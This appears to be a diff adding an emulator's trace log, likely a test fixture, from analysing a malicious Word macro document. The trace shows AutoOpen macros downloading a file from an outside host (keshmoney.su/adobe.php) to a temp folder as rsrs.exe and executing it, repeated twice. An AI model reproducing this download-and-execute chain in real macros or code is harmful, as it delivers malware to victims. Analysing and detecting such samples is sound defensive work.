@@ -1,0 +1,20 @@
+DOC:document                                     , Load              , opened Word 97-2003 document (.doc); container: CFB compound file
+DOC:document                                     , RuntimeWarning    , summary warning: CFB strict reader rejected input; using tolerant directory recovery: Malformed FAT (FAT has 81 entries, but file has only 80 sectors)
+DOC:document                                     , RuntimeWarning    , VBA project warning: recovered VBA project from orphaned CFB directory streams
+DOC:document                                     , EmulationFlow     , VBA source flow: exact; entrypoints: AutoOpen, Auto_Open
+VBA:NewMacros.bas:33::C0rlinge34                 , FullEvaluation    , On Error ResumeNext
+VBA:NewMacros.bas:39::C0rlinge34                 , EnvEmulation      , Environ("TEMP") -> "C:\\Users\\Public\\Temp"
+VBA:NewMacros.bas:40::C0rlinge34                 , HostAction        , Kill "C:\\Users\\Public\\Temp\\rsrs.exe"
+VBA:NewMacros.bas:42::C0rlinge34                 , StringValue       , Sgwamyu64 -> "http://keshmoney.su/adobe.php"
+VBA:NewMacros.bas:23::G4wringro                  , EnvEmulation      , Environ("TEMP") -> "C:\\Users\\Public\\Temp"
+VBA:NewMacros.bas:24::G4wringro                  , HostAction        , urlmon!URLDownloadToFileA(0, "http://keshmoney.su/adobe.php", "C:\\Users\\Public\\Temp\\rsrs.exe", 0, 0)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"http://keshmoney.su/adobe.php","C:\\Users\\Public\\Temp\\rsrs.exe",0,0) -> 0 [PartialEvaluation]
+VBA:NewMacros.bas:26::G4wringro                  , HostAction        , Shell("C:\\Users\\Public\\Temp\\rsrs.exe")
+VBA:NewMacros.bas:33::C0rlinge34                 , FullEvaluation    , On Error ResumeNext
+VBA:NewMacros.bas:39::C0rlinge34                 , EnvEmulation      , Environ("TEMP") -> "C:\\Users\\Public\\Temp"
+VBA:NewMacros.bas:40::C0rlinge34                 , HostAction        , Kill "C:\\Users\\Public\\Temp\\rsrs.exe"
+VBA:NewMacros.bas:42::C0rlinge34                 , StringValue       , Sgwamyu64 -> "http://keshmoney.su/adobe.php"
+VBA:NewMacros.bas:23::G4wringro                  , EnvEmulation      , Environ("TEMP") -> "C:\\Users\\Public\\Temp"
+VBA:NewMacros.bas:24::G4wringro                  , HostAction        , urlmon!URLDownloadToFileA(0, "http://keshmoney.su/adobe.php", "C:\\Users\\Public\\Temp\\rsrs.exe", 0, 0)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"http://keshmoney.su/adobe.php","C:\\Users\\Public\\Temp\\rsrs.exe",0,0) -> 0 [PartialEvaluation]
+VBA:NewMacros.bas:26::G4wringro                  , HostAction        , Shell("C:\\Users\\Public\\Temp\\rsrs.exe")
